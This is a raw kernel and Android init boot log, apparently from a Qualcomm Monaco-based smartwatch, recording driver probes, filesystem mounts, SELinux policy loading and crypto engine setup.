+[-] PS| <3>[    1.211019][    T8] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <6>[    1.212623][    T1] : msg_ram: 4000, msg_ram_size: 123802384
+[-] PS| <6>[    1.216021][    T7] qcom_smd_rpm_probe: RPM-SMD running version 0
+[-] PS| <3>[    1.228797][    T8] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.228833][    T8] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <6>[    1.230527][    T1] NET: Registered PF_QIPCRTR protocol family
+[-] PS| <6>[    1.249107][    T8] qcom-clk-smd-rpm soc:qcom,rpmcc: Registered RPM clocks
+[-] PS| <3>[    1.249742][    T8] gcc-monaco 1400000.clock-controller: Failed to register GCC clocks
+[-] PS| <6>[    1.252257][    T8] pm5100_s1_floor_level: Bringing 1uV into 16-16uV
+[-] PS| <6>[    1.252857][    T8] gcc_camss_top_gdsc: supplied by pm5100_s1_level
+[-] PS| <6>[    1.252929][    T8] gcc_usb20_prim_gdsc: supplied by pm5100_s1_level
+[-] PS| <6>[    1.252969][    T8] gcc_vcodec0_gdsc: supplied by pm5100_s1_level
+[-] PS| <6>[    1.253006][    T8] gcc_venus_gdsc: supplied by pm5100_s1_level
+[-] PS| <6>[    1.253043][    T8] hlos1_vote_mm_snoc_mmu_tbu_nrt_gdsc: supplied by pm5100_s1_level
+[-] PS| <6>[    1.253126][    T8] hlos1_vote_mm_snoc_mmu_tbu_rt_gdsc: supplied by pm5100_s1_level
+[-] PS| <6>[    1.253186][    T8] gpu_cx_gdsc: supplied by pm5100_s1_level
+[-] PS| <6>[    1.253231][    T8] gpu_gx_gdsc: supplied by pm5100_s1_level
+[-] PS| <6>[    1.253844][    T8] pm5100_s1_level_ao: Bringing 1uV into 16-16uV
+[-] PS| <6>[    1.264601][    T8] pm5100_l3_level: Bringing 1uV into 16-16uV
+[-] PS| <6>[    1.266631][    T8] pm5100_l3_level_ao: Bringing 1uV into 16-16uV
+[-] PS| <6>[    1.270502][    T8] pm5100_l4_level: Bringing 1uV into 16-16uV
+[-] PS| <6>[    1.272404][    T8] pm5100_l5_level: Bringing 1uV into 16-16uV
+[-] PS| <6>[    1.302998][    T8] pm5100_l25: supplied by pm5100_l12
+[-] PS| <6>[    1.312831][    T8] qnoc-monaco soc:interconnect: Registered Monaco ICC
+[-] PS| <6>[    1.313735][    T8] qnoc-monaco soc:interconnect@0: Registered Monaco ICC
+[-] PS| <6>[    1.314546][    T8] qnoc-monaco soc:interconnect@1: Registered Monaco ICC
+[-] PS| <6>[    1.315661][    T8] qnoc-monaco 1900000.interconnect: Registered Monaco ICC
+[-] PS| <6>[    1.316765][    T8] qnoc-monaco 4480000.interconnect: Registered Monaco ICC
+[-] PS| <3>[    1.328329][    T8] qti_hwkm_probe 1293:HWKM probe ends
+[-] PS| <3>[    1.329943][    T8] qsmmuv500-tbu c7f5000.anoc_1_tbu: of_icc_get_by_index: invalid path=-517
+[-] PS| <3>[    1.331957][    T8] qsmmuv500-tbu c7f9000.mm_rt_tbu: of_icc_get_by_index: invalid path=-517
+[-] PS| <3>[    1.334593][    T8] qsmmuv500-tbu c7fd000.mm_nrt_tbu: of_icc_get_by_index: invalid path=-517
+[-] PS| <3>[    1.335182][    T8] platform c7f5000.anoc_1_tbu: TBU failed probe, QSMMUV500 cannot continue!
+[-] PS| <6>[    1.336913][    T8] mdss_core_gdsc: supplied by pm5100_s1_level
+[-] PS| <6>[    1.354351][    T8] gcc-monaco 1400000.clock-controller: Registered GCC clocks
+[-] PS| <4>[    1.357229][    T8] qcom-bwmon: Zone thres larger than hw limit: hi:97 med:400 lo:0
+[-] PS| <6>[    1.359155][    T8] qnoc-monaco 1880000.interconnect: Registered Monaco ICC
+[-] PS| <5>[    1.361464][    T8] arm-smmu c600000.apps-smmu: probing hardware configuration...
+[-] PS| <5>[    1.361494][    T8] arm-smmu c600000.apps-smmu: SMMUv2 with:
+[-] PS| <5>[    1.361516][    T8] arm-smmu c600000.apps-smmu: 	stage 1 translation
+[-] PS| <5>[    1.361527][    T8] arm-smmu c600000.apps-smmu: 	non-coherent table walk
+[-] PS| <5>[    1.361537][    T8] arm-smmu c600000.apps-smmu: 	(IDR0.CTTW overridden by FW configuration)
+[-] PS| <5>[    1.361548][    T8] arm-smmu c600000.apps-smmu: 	stream matching with 40 register groups
+[-] PS| <5>[    1.361567][    T8] arm-smmu c600000.apps-smmu: 	50 context banks (0 stage-2 only)
+[-] PS| <5>[    1.361597][    T8] arm-smmu c600000.apps-smmu: 	Supported page sizes: 0x61311000
+[-] PS| <5>[    1.361608][    T8] arm-smmu c600000.apps-smmu: 	Stage-1: 36-bit VA -> 36-bit IPA
+[-] PS| <3>[    1.366355][    T8] qcom-cpufreq-hw f521000.qcom,cpufreq-hw: IRQ index 0 not found
+[-] PS| <6>[    1.367349][    T8] cpu cpu0: EM: created perf domain
+[-] PS| <6>[    1.368058][    T8] geni_se_qup 4ac0000.qcom,qupv3_0_geni_se: Adding to iommu group 0
+[-] PS| <3>[    1.373425][    T8] qcom_geni_serial 4a98000.qcom,qup_uart: qcom_geni_serial_probe, Console Disabled
+[-] PS| <6>[    1.373674][    T8] irq: IRQ155: trimming hierarchy from :soc:interrupt-controller@f200000-1
+[-] PS| <6>[    1.383675][   T10] sdhci_msm 4744000.sdhci: Adding to iommu group 1
+[-] PS| <6>[    1.384054][    T8] disp_cc-monaco 5f00000.clock-controller: Registered DISP CC clocks
+[-] PS| <4>[    1.385259][   T10] sdhci_msm 4744000.sdhci: nvmem cell get failed
+[-] PS| <4>[    1.389713][   T10] sdhci_msm 4744000.sdhci: TCXO clk not present (-2)
+[-] PS| <3>[    1.389746][   T10] sdhci_msm 4744000.sdhci: Failed to get bus_scale data
+[-] PS| <6>[    1.495794][   T10] sdhci_msm 4744000.sdhci: Found QC Inline Crypto Engine (ICE) v3.2.0
+[-] PS| <6>[    1.495836][   T10] mmc0: CQHCI version 5.10
+[-] PS| <6>[    1.528753][   T10] mmc0: SDHCI controller on 4744000.sdhci [4744000.sdhci] using ADMA 64-bit
+[-] PS| <6>[    1.528774][   T10] sdhci_msm 4744000.sdhci: mmc0: CQE init: success
+[-] PS| <6>[    1.592410][   T53] mmc0: Command Queue Engine enabled
+[-] PS| <6>[    1.592435][   T53] mmc0: new HS400 Enhanced strobe MMC card at address 0001
+[-] PS| <6>[    1.592951][   T53] mmcblk0: mmc0:0001 JUBNTA 29.3 GiB 
+[-] PS| <6>[    1.596239][   T53]  mmcblk0: p1 p2 p3 p4 p5 p6 p7 p8 p9 p10 p11 p12 p13 p14 p15 p16 p17 p18 p19 p20 p21 p22 p23 p24 p25 p26 p27 p28 p29 p30 p31 p32 p33 p34 p35 p36 p37 p38 p39 p40 p41 p42 p43 p44 p45 p46 p47 p48 p49 p50 p51 p52 p53 p54 p55 p56 p57 p58 p59 p60 p61 p62
+[-] PS| <6>[    1.600060][   T53] mmcblk0boot0: mmc0:0001 JUBNTA 4.00 MiB 
+[-] PS| <6>[    1.601431][   T53] mmcblk0boot1: mmc0:0001 JUBNTA 4.00 MiB 
+[-] PS| <6>[    1.602476][   T53] mmcblk0rpmb: mmc0:0001 JUBNTA 4.00 MiB, chardev (235:0)
+[-] PS| <6>[    1.610427][    T1] EXT4-fs (mmcblk0p24): mounted filesystem with ordered data mode. Opts: discard. Quota mode: none.
+[-] PS| <6>[    1.642474][    T1] device-mapper: verity: sha256 using implementation "sha256-ce"
+[-] PS| <4>[    1.651658][    T1] EXT4-fs (dm-6): mounting with "discard" option, but the device does not support discard
+[-] PS| <6>[    1.651688][    T1] EXT4-fs (dm-6): mounted filesystem without journal. Opts: barrier=1,discard. Quota mode: none.
+[-] PS| <6>[    1.661159][    T1] device-mapper: verity: sha256 using implementation "sha256-ce"
+[-] PS| <4>[    1.670052][    T1] EXT4-fs (dm-7): mounting with "discard" option, but the device does not support discard
+[-] PS| <6>[    1.670083][    T1] EXT4-fs (dm-7): mounted filesystem without journal. Opts: barrier=1,discard. Quota mode: none.
+[-] PS| <6>[    1.673395][    T1] device-mapper: verity: sha256 using implementation "sha256-ce"
+[-] PS| <4>[    1.680857][    T1] EXT4-fs (dm-8): mounting with "discard" option, but the device does not support discard
+[-] PS| <6>[    1.680887][    T1] EXT4-fs (dm-8): mounted filesystem without journal. Opts: barrier=1,discard. Quota mode: none.
+[-] PS| <6>[    1.684201][    T1] device-mapper: verity: sha256 using implementation "sha256-ce"
+[-] PS| <4>[    1.693900][    T1] EXT4-fs (dm-9): mounting with "discard" option, but the device does not support discard
+[-] PS| <6>[    1.693929][    T1] EXT4-fs (dm-9): mounted filesystem without journal. Opts: barrier=1,discard. Quota mode: none.
+[-] PS| <6>[    1.697355][    T1] device-mapper: verity: sha256 using implementation "sha256-ce"
+[-] PS| <4>[    1.710215][    T1] EXT4-fs (dm-10): mounting with "discard" option, but the device does not support discard
+[-] PS| <6>[    1.710246][    T1] EXT4-fs (dm-10): mounted filesystem without journal. Opts: barrier=1,discard. Quota mode: none.
+[-] PS| <6>[    1.713583][    T1] device-mapper: verity: sha256 using implementation "sha256-ce"
+[-] PS| <4>[    1.719356][    T1] EXT4-fs (dm-11): mounting with "discard" option, but the device does not support discard
+[-] PS| <6>[    1.719387][    T1] EXT4-fs (dm-11): mounted filesystem without journal. Opts: barrier=1,discard. Quota mode: none.
+[-] PS| <4>[    1.720915][    T1] EXT4-fs (mmcblk0p26): Ignoring removed nomblk_io_submit option
+[-] PS| <4>[    1.721807][    T1] EXT4-fs (mmcblk0p26): warning: mounting unchecked fs, running e2fsck is recommended
+[-] PS| <6>[    1.722230][    T1] EXT4-fs (mmcblk0p26): mounted filesystem without journal. Opts: errors=remount-ro,nomblk_io_submit. Quota mode: none.
+[-] PS| <14>[    1.737689][    T1] e2fsck: executing /system/bin/e2fsck failed: No such file or directory
+[-] PS| <6>[    1.737714][  T136] init (136) used greatest stack depth: 10720 bytes left
+[-] PS| <14>[    1.737749][    T1] e2fsck: e2fsck terminated by exit(255)
+[-] PS| <14>[    1.737749][    T1] 
+[-] PS| <6>[    1.739243][    T1] EXT4-fs (mmcblk0p26): mounted filesystem without journal. Opts: discard. Quota mode: none.
+[-] PS| <4>[    1.778978][    T1] printk: init: 184 output lines suppressed due to ratelimiting
+[-] PS| <14>[    1.934189][    T1] init: [libfs_mgr]dt_fstab: Skip disabled entry for partition vendor
+[-] PS| <14>[    1.934304][    T1] init: [libfs_mgr]dt_fstab: Skip disabled entry for partition system
+[-] PS| <14>[    1.946313][    T1] init: Opening SELinux policy
+[-] PS| <14>[    1.950679][    T1] init: Falling back to standard signature check. TODO implementent support for fsverity SEPolicy.
+[-] PS| <14>[    1.950868][    T1] init: Error: Apex SEPolicy failed signature check
+[-] PS| <14>[    1.950960][    T1] init: Loading APEX Sepolicy from /system/etc/selinux/apex/SEPolicy.zip
+[-] PS| <11>[    1.951127][    T1] init: Failed to open package /system/etc/selinux/apex/SEPolicy.zip: No such file or directory
+[-] PS| <14>[    1.965630][    T1] init: Loading SELinux policy
+[-] PS| <6>[    2.006869][    T1] SELinux:  Permission bpf in class capability2 not defined in policy.
+[-] PS| <6>[    2.006892][    T1] SELinux:  Permission checkpoint_restore in class capability2 not defined in policy.
+[-] PS| <6>[    2.006914][    T1] SELinux:  Permission bpf in class cap2_userns not defined in policy.
+[-] PS| <6>[    2.006920][    T1] SELinux:  Permission checkpoint_restore in class cap2_userns not defined in policy.
+[-] PS| <6>[    2.007038][    T1] SELinux:  Class mctp_socket not defined in policy.
+[-] PS| <6>[    2.007052][    T1] SELinux: the above unknown classes and permissions will be denied
+[-] PS| <6>[    2.013153][    T1] SELinux:  policy capability network_peer_controls=1
+[-] PS| <6>[    2.013179][    T1] SELinux:  policy capability open_perms=1
+[-] PS| <6>[    2.013184][    T1] SELinux:  policy capability extended_socket_class=1
+[-] PS| <6>[    2.013189][    T1] SELinux:  policy capability always_check_network=0
+[-] PS| <6>[    2.013193][    T1] SELinux:  policy capability cgroup_seclabel=0
+[-] PS| <6>[    2.013198][    T1] SELinux:  policy capability nnp_nosuid_transition=1
+[-] PS| <6>[    2.013202][    T1] SELinux:  policy capability genfs_seclabel_symlinks=0
+[-] PS| <6>[    2.013207][    T1] SELinux:  policy capability ioctl_skip_cloexec=0
+[-] PS| <5>[    2.250246][   T54] audit: type=1403 audit(3051238.559:2): auid=4294967295 ses=4294967295 lsm=selinux res=1
+[-] PS| <14>[    2.261267][    T1] selinux: SELinux: Loaded file_contexts
+[-] PS| <14>[    2.261295][    T1] selinux: 
+[-] PS| <5>[    2.276983][   T54] audit: type=1404 audit(3051238.583:3): enforcing=1 old_enforcing=0 auid=4294967295 ses=4294967295 enabled=1 old-enabled=1 lsm=selinux res=1
+[-] PS| <14>[    2.301575][    T1] init: init second stage started!
+[-] PS| <14>[    2.396152][    T1] init: Using Android DT directory /proc/device-tree/firmware/android/
+[-] PS| <11>[    2.397450][    T1] init: Init cannot set 'ro.boot.hardware' to 'dace': Read-only property was already set
+[-] PS| <12>[    2.411623][    T1] init: Couldn't load property file '/vendor/default.prop': open() failed: No such file or directory: No such file or directory
+[-] PS| <11>[    2.416021][    T1] init: Do not have permissions to set 'persist.backup.ntpServer' to '0.pool.ntp.org' in property file '/vendor/build.prop': SELinux permission check failed
+[-] PS| <12>[    2.416144][    T1] init: Overriding previous property 'dalvik.vm.heapstartsize':'32m' with new value '8m'
+[-] PS| <12>[    2.416185][    T1] init: Overriding previous property 'dalvik.vm.heapsize':'256m' with new value '128m'
+[-] PS| <12>[    2.416236][    T1] init: Overriding previous property 'dalvik.vm.heapminfree':'8m' with new value '6m'
+[-] PS| <12>[    2.416273][    T1] init: Overriding previous property 'dalvik.vm.heapmaxfree':'32m' with new value '8m'
+[-] PS| <11>[    2.418529][    T1] init: Do not have permissions to set 'persist.demo.hdmirotationlock' to 'false' in property file '/vendor/build.prop': SELinux permission check failed
+[-] PS| <5>[    2.534929][   T54] audit: type=1107 audit(3051238.843:4): pid=1 uid=0 auid=4294967295 ses=4294967295 subj=u:r:init:s0 msg='avc:  denied  { read } for property=ro.logdumpd.enabled pid=0 uid=0 gid=0 scontext=u:r:vendor_init:s0 tcontext=u:object_r:default_prop:s0 tclass=file permissive=0'
+[-] PS| <3>[    2.646170][    T1] cgroup: Unknown subsys name 'schedtune'
+[-] PS| <11>[    2.704942][  T142] linkerconfig: Unable to access VNDK APEX at path: /apex/com.android.vndk.v33: No such file or directory
+[-] PS| <11>[    2.705216][  T142] linkerconfig: Unable to access VNDK APEX at path: /apex/com.android.vndk.v33: No such file or directory
+[-] PS| <6>[    2.711255][  T142] linkerconfig (142) used greatest stack depth: 10704 bytes left
+[-] PS| <14>[    2.744701][  T143] ueventd: ueventd started!
+[-] PS| <14>[    2.752278][  T143] selinux: SELinux: Loaded file_contexts
+[-] PS| <14>[    2.752306][  T143] selinux: 
+[-] PS| <14>[    2.752651][  T143] ueventd: Parsing file /system/etc/ueventd.rc...
+[-] PS| <14>[    2.753644][  T143] ueventd: Added '/vendor/etc/ueventd.rc' to import list
+[-] PS| <14>[    2.753689][  T143] ueventd: Added '/odm/etc/ueventd.rc' to import list
+[-] PS| <14>[    2.754501][  T143] ueventd: Parsing file /vendor/etc/ueventd.rc...
+[-] PS| <11>[    2.759010][  T143] ueventd: /vendor/etc/ueventd.rc: 36: ignoring duplicate subsystem entry
+[-] PS| <11>[    2.763425][  T143] ueventd: /vendor/etc/ueventd.rc: 195: /sys/ lines must have 5 or 6 entries
+[-] PS| <11>[    2.765685][  T143] ueventd: /vendor/etc/ueventd.rc: 512: Invalid section keyword found
+[-] PS| <14>[    2.802971][  T144] apexd: Bootstrap subcommand detected
+[-] PS| <14>[    2.803061][  T144] apexd: ActivateFlattenedApex
+[-] PS| <14>[    2.803118][  T144] apexd: Scanning /system/apex
+[-] PS| <14>[    2.805437][  T144] apexd: Bind mounting /system/apex/com.android.adbd onto /apex/com.android.adbd
+[-] PS| <14>[    2.806925][  T144] apexd: Bind mounting /system/apex/com.android.adservices onto /apex/com.android.adservices
+[-] PS| <14>[    2.808353][  T144] apexd: Bind mounting /system/apex/com.android.appsearch onto /apex/com.android.appsearch
+[-] PS| <14>[    2.809806][  T144] apexd: Bind mounting /system/apex/com.android.art onto /apex/com.android.art
+[-] PS| <14>[    2.811511][  T144] apexd: Bind mounting /system/apex/com.android.btservices onto /apex/com.android.btservices
+[-] PS| <14>[    2.813305][  T144] apexd: Bind mounting /system/apex/com.android.conscrypt onto /apex/com.android.conscrypt
+[-] PS| <14>[    2.814910][  T144] apexd: Bind mounting /system/apex/com.android.extservices.gms-prebuilt onto /apex/com.android.extservices
+[-] PS| <4>[    2.873017][  T144] printk: apexd: 24 output lines suppressed due to ratelimiting
+[-] PS| <6>[    3.374032][  T150] boringssl_self_ (150) used greatest stack depth: 10416 bytes left
+[-] PS| <14>[    3.775034][  T173] modprobe: Loading module /vendor/lib/modules/phy-xgene.ko with args ''
+[-] PS| <14>[    3.778945][  T173] modprobe: Loaded kernel module /vendor/lib/modules/phy-xgene.ko
+[-] PS| <6>[    4.498647][  T187] 1610000.qcom,msm-eud: ttyEUD0 at MMIO 0x0 (irq = 19, base_baud = 0) is a EUD UART
+[-] PS| <3>[    4.584061][  T195] Bad part number
+[-] PS| <6>[    4.584093][  T195] Info: adsprpc (2976): modprobe: fastrpc_get_cdsp_status: cdsp available with status: 1
+[-] PS| <6>[    4.584177][  T195] Info: adsprpc (2997): modprobe: fastrpc_lowest_capacity_corecount: lowest capacity core count: 4
+[-] PS| <6>[    4.584687][  T195] fastrpc soc:qcom,msm-adsprpc-mem: assigned reserved memory node adsp_region
+[-] PS| <6>[    4.584846][  T195] Info: adsprpc (8057): modprobe: init_secure_vmid_list: secure VMID = 22
+[-] PS| <6>[    4.584856][  T195] Info: adsprpc (8057): modprobe: init_secure_vmid_list: secure VMID = 37
+[-] PS| <6>[    4.587048][  T191] msm_sps_probe: sps:sps is ready
+[-] PS| <6>[    4.604941][  T193] qti,pmic-lpm 1c40000.qcom,spmi:qcom,pm5100@0:qti,pmic-lpm@7200: qti-pmic-lpm probe successful
+[-] PS| <6>[    4.682428][  T195] adsprpc: fastrpc_setup_service_locator: pdr_add_lookup enabled for avs/audio (audio_pdr_adsprpc, msm/adsp/audio_pd), DTSI (qcom,fastrpc-adsp-audio-pdr)
+[-] PS| <6>[    4.689430][  T195] adsprpc: fastrpc_setup_service_locator: pdr_add_lookup enabled for tms/servreg (sensors_pdr_adsprpc, msm/adsp/sensor_pd), DTSI (qcom,fastrpc-adsp-sensors-pdr)
+[-] PS| <6>[    4.690013][  T195] fastrpc soc:qcom,msm_fastrpc:qcom,msm_fastrpc_compute_cb1: Adding to iommu group 2
+[-] PS| <6>[    4.694385][  T195] fastrpc soc:qcom,msm_fastrpc:qcom,msm_fastrpc_compute_cb2: Adding to iommu group 3
+[-] PS| <6>[    4.695833][  T195] fastrpc soc:qcom,msm_fastrpc:qcom,msm_fastrpc_compute_cb3: Adding to iommu group 4
+[-] PS| <4>[    4.696299][  T246] qce50_dlkm: loading out-of-tree module taints kernel.
+[-] PS| <6>[    4.697676][  T195] fastrpc soc:qcom,msm_fastrpc:qcom,msm_fastrpc_compute_cb4: Adding to iommu group 5
+[-] PS| <6>[    4.698727][  T195] fastrpc soc:qcom,msm_fastrpc:qcom,msm_fastrpc_compute_cb5: Adding to iommu group 6
+[-] PS| <6>[    4.700274][  T195] adsprpc: fastrpc_device_init: SSR notifier registered for lpass
+[-] PS| <6>[    4.700312][  T195] adsprpc: fastrpc_device_init: SSR notifier registered for mpss
+[-] PS| <6>[    4.700324][  T195] adsprpc: fastrpc_device_init: SSR notifier registered for dsps
+[-] PS| <4>[    4.701017][  T199] usb_phy_generic soc:usb_nop_phy: supply vcc not found, using dummy regulator
+[-] PS| <4>[    4.701746][  T199] usb_phy_generic soc:usb_nop_phy: dummy supplies not allowed for exclusive requests
+[-] PS| <6>[    4.703632][  T184] input: slate-spi as /devices/platform/soc/soc:qcom,slate-events-bridge/input/input0
+[-] PS| <6>[    4.704226][  T195] adsprpc: fastrpc_device_init: SSR notifier registered for cdsp
+[-] PS| <6>[    4.704269][  T195] adsprpc: fastrpc_device_init: SSR notifier registered for cdsp1
+[-] PS| <6>[    4.704282][  T195] adsprpc: fastrpc_device_init: SSR notifier registered for gpdsp0
+[-] PS| <6>[    4.704293][  T195] adsprpc: fastrpc_device_init: SSR notifier registered for gpdsp1
+[-] PS| <6>[    4.712279][  T246] qce 1b20000.qcedev: Adding to iommu group 7
+[-] PS| <4>[    4.773470][  T246] qcedev_probe_device: No icc avg BW set, using default
+[-] PS| <4>[    4.773490][  T246] qcedev_probe_device: No icc peak BW set, using default
+[-] PS| <6>[    4.775616][  T246] qce 1b20000.qcedev: QTI Crypto 5.6.0 device found @0x1b20000
+[-] PS| <6>[    4.776002][  T246] sps_register_bam_device: sps:BAM 0x0000000001b04000 is registered
+[-] PS| <6>[    4.776150][  T246] sps_bam_enable: sps:BAM 0x0000000001b04000 (va:0x0000000000000000) enabled: ver:0x27, number of pipes:16
+[-] PS| <6>[    4.776337][  T246] QCE50: qce_sps_init:  QTI MSM CE-BAM at 0x0000000001b04000 irq 16
+[-] PS| <6>[    4.779500][  T246] qce 1b20000.qcedev:qcom_cedev_ns_cb: Adding to iommu group 8
+[-] PS| <6>[    4.780858][  T238]  cs_system_cfg: CoreSight Configuration manager initialised
+[-] PS| <6>[    4.790420][  T238] coresight-csr 8001000.csr: CSR initialized: coresight-csr
+[-] PS| <6>[    4.791079][  T238] coresight-csr 8a03000.csr: CSR initialized: coresight-swao-csr
+[-] PS| <6>[    4.802516][  T246] qce 1b20000.qcedev:qcom_cedev_s_cb: Adding to iommu group 9
+[-] PS| <6>[    4.887518][  T176] monaco-debugcc soc:clock-controller@0: Registered debug measure clocks
+[-] PS| <6>[    4.890265][  T177] gpu_cc-monaco 5990000.clock-controller: Registered GPU CC clocks
+[-] PS| <5>[    4.930095][    T8] arm-smmu 59a0000.kgsl-smmu: probing hardware configuration...
+[-] PS| <5>[    4.930116][    T8] arm-smmu 59a0000.kgsl-smmu: SMMUv2 with:
+[-] PS| <5>[    4.930139][    T8] arm-smmu 59a0000.kgsl-smmu: 	stage 1 translation
+[-] PS| <5>[    4.930145][    T8] arm-smmu 59a0000.kgsl-smmu: 	non-coherent table walk
+[-] PS| <5>[    4.930151][    T8] arm-smmu 59a0000.kgsl-smmu: 	(IDR0.CTTW overridden by FW configuration)
+[-] PS| <5>[    4.930158][    T8] arm-smmu 59a0000.kgsl-smmu: 	stream matching with 4 register groups
+[-] PS| <5>[    4.930177][    T8] arm-smmu 59a0000.kgsl-smmu: 	5 context banks (0 stage-2 only)
+[-] PS| <5>[    4.930218][    T8] arm-smmu 59a0000.kgsl-smmu: 	Supported page sizes: 0x61311000
+[-] PS| <5>[    4.930224][    T8] arm-smmu 59a0000.kgsl-smmu: 	Stage-1: 48-bit VA -> 36-bit IPA
+[-] PS| <3>[    4.931024][  T206] qcom,qpnp-power-on 1c40000.qcom,spmi:qcom,pm5100@0:pon_hlos@1300: IRQ pmic-wd-bark not found
+[-] PS| <6>[    4.931189][  T206] input: qpnp_pon as /devices/platform/soc/1c40000.qcom,spmi/spmi-0/0-00/1c40000.qcom,spmi:qcom,pm5100@0:pon_hlos@1300/input/input1
+[-] PS| <6>[    4.937432][  T202] usbcore: registered new interface driver usb_ehset_test
+[-] PS| <6>[    4.941636][  T207] qcom-hv-haptics 1c40000.qcom,spmi:qcom,pm5100@0:qcom,hv-haptics@f000: haptics revision: HAP_CFG 0x3, HAP_PTN 0x3
+[-] PS| <3>[    4.942758][  T207] qcom-hv-haptics 1c40000.qcom,spmi:qcom,pm5100@0:qcom,hv-haptics@f000: in_boot = 1,rc_clk_cal = 1, auto_res_done = 1,cal_tlra_cl_sts=0x4f9
+[-] PS| <6>[    4.955399][  T209] gpi_dma 4a00000.qcom,gpi-dma: Adding to iommu group 10
+[-] PS| <6>[    4.969530][  T207] input: qcom-hv-haptics as /devices/platform/soc/1c40000.qcom,spmi/spmi-0/0-00/1c40000.qcom,spmi:qcom,pm5100@0:qcom,hv-haptics@f000/input/input2
+[-] PS| <6>[    5.052521][  T209] i2c_geni 4a80000.i2c: Bus frequency is set to 400000Hz.
+[-] PS| <6>[    5.109240][   T93] core_ctl: Creating CPU group 0
+[-] PS| <6>[    5.109261][   T93] core_ctl: Init CPU0 state
+[-] PS| <6>[    5.109266][   T93] core_ctl: Init CPU1 state
+[-] PS| <6>[    5.109270][   T93] core_ctl: Init CPU2 state
+[-] PS| <6>[    5.109274][   T93] core_ctl: Init CPU3 state
+[-] PS| <6>[    5.278701][  T209] i2c_geni 4a80000.i2c: I2C probed
+[-] PS| <6>[    5.348595][  T209] i2c_geni 4a84000.i2c: Bus frequency is set to 400000Hz.
+[-] PS| <6>[    5.369357][  T223] IPA framework init
+[-] PS| <6>[    5.502428][   T53] cnss_plat: CNSS Platform IPC QMI Service is started
+[-] PS| <6>[    5.557717][  T235] coresight coresight-cti-cortex_m3: CTI initialized
+[-] PS| <6>[    5.558137][  T235] coresight coresight-cti-apss-cti0: CTI initialized
+[-] PS| <6>[    5.558472][  T235] coresight coresight-cti-apss-cti1: CTI initialized
+[-] PS| <6>[    5.558790][  T235] coresight coresight-cti-mss-q6: CTI initialized
+[-] PS| <6>[    5.559073][  T235] coresight coresight-cti-mapss: CTI initialized
+[-] PS| <6>[    5.559346][  T235] coresight coresight-cti-dlct-cti0: CTI initialized
+[-] PS| <6>[    5.559622][  T235] coresight coresight-cti-dlct-cti1: CTI initialized
+[-] PS| <6>[    5.559903][  T235] coresight coresight-cti-dlct-cti2: CTI initialized
+[-] PS| <6>[    5.560170][  T235] coresight coresight-cti-dlct-cti3: CTI initialized
+[-] PS| <6>[    5.560443][  T235] coresight coresight-cti0: CTI initialized
+[-] PS| <6>[    5.560713][  T235] coresight coresight-cti1: CTI initialized
+[-] PS| <6>[    5.561001][  T235] coresight coresight-cti2: CTI initialized
+[-] PS| <6>[    5.561438][  T235] coresight coresight-cti3: CTI initialized
+[-] PS| <6>[    5.561884][  T235] coresight coresight-cti4: CTI initialized
+[-] PS| <6>[    5.562283][  T235] coresight coresight-cti5: CTI initialized
+[-] PS| <6>[    5.562657][  T235] coresight coresight-cti6: CTI initialized
+[-] PS| <6>[    5.563017][  T235] coresight coresight-cti7: CTI initialized
+[-] PS| <6>[    5.569165][  T235] coresight coresight-cti8: CTI initialized
+[-] PS| <6>[    5.570008][  T235] coresight coresight-cti9: CTI initialized
+[-] PS| <6>[    5.577140][  T235] coresight coresight-cti10: CTI initialized
+[-] PS| <6>[    5.581170][  T235] coresight coresight-cti11: CTI initialized
+[-] PS| <3>[    5.589497][  T227] slatecom: is_slatecom_ready: driver not probed yet
+[-] PS| <6>[    5.605953][  T209] i2c_geni 4a84000.i2c: I2C probed
+[-] PS| <6>[    5.628799][  T244] QSEECOM: qseecom_init_control: qseecom.qsee_version = 0x1402000
+[-] PS| <6>[    5.628878][  T244] qseecom 61800000.qseecom: assigned reserved memory node qseecom_region
+[-] PS| <4>[    5.628902][  T244] QSEECOM: qseecom_retrieve_ce_data: Device does not support PFE
+[-] PS| <6>[    5.633170][  T235] coresight coresight-cti12: CTI initialized
+[-] PS| <6>[    5.737779][  T235] coresight coresight-cti13: CTI initialized
+[-] PS| <6>[    5.738243][  T235] coresight coresight-cti14: CTI initialized
+[-] PS| <6>[    5.738649][  T235] coresight coresight-cti15: CTI initialized
+[-] PS| <6>[    5.842892][  T239] coresight-remote-etm soc:audio_etm0: Remote ETM initialized
+[-] PS| <6>[    5.843732][  T239] coresight-remote-etm soc:modem_etm0: Remote ETM initialized
+[-] PS| <6>[    5.843827][  T209] modprobe (209) used greatest stack depth: 10208 bytes left
+[-] PS| <6>[    5.914259][  T273] remoteproc remoteproc0: ab00000.remoteproc-adsp is available
+[-] PS| <6>[    5.914447][  T247] qcrypto 1b20000.qcrypto: Adding to iommu group 11
+[-] PS| <6>[    5.949399][  T243] slate_mobvoi_rpc:slate_mobvoi_rpc_probe success
+[-] PS| <6>[    5.951082][  T247] QCE50: __qce_get_device_tree_data: CE operating frequency is not defined, setting to default 100MHZ
+[-] PS| <6>[    5.951628][  T247] qcrypto 1b20000.qcrypto: QTI Crypto 5.6.0 device found @0x1b20000
+[-] PS| <6>[    5.951914][  T247] QCE50: qce_sps_init:  QTI MSM CE-BAM at 0x0000000001b04000 irq 16
+[-] PS| <6>[    5.962897][  T247] qcrypto 1b20000.qcrypto: qcrypto-ecb-aes
+[-] PS| <6>[    5.962922][  T247] qcrypto 1b20000.qcrypto: qcrypto-cbc-aes
+[-] PS| <6>[    5.962933][  T247] qcrypto 1b20000.qcrypto: qcrypto-ctr-aes
+[-] PS| <6>[    5.962943][  T247] qcrypto 1b20000.qcrypto: qcrypto-ecb-des
+[-] PS| <6>[    5.962954][  T247] qcrypto 1b20000.qcrypto: qcrypto-cbc-des
+[-] PS| <6>[    5.962967][  T247] qcrypto 1b20000.qcrypto: qcrypto-ecb-3des
+[-] PS| <6>[    5.962978][  T247] qcrypto 1b20000.qcrypto: qcrypto-cbc-3des
+[-] PS| <6>[    5.962991][  T247] qcrypto 1b20000.qcrypto: qcrypto-xts-aes
+[-] PS| <6>[    5.963004][  T247] qcrypto 1b20000.qcrypto: qcrypto-sha1
+[-] PS| <6>[    5.963016][  T247] qcrypto 1b20000.qcrypto: qcrypto-sha256
+[-] PS| <6>[    5.963038][  T247] qcrypto 1b20000.qcrypto: qcrypto-aead-hmac-sha1-cbc-aes
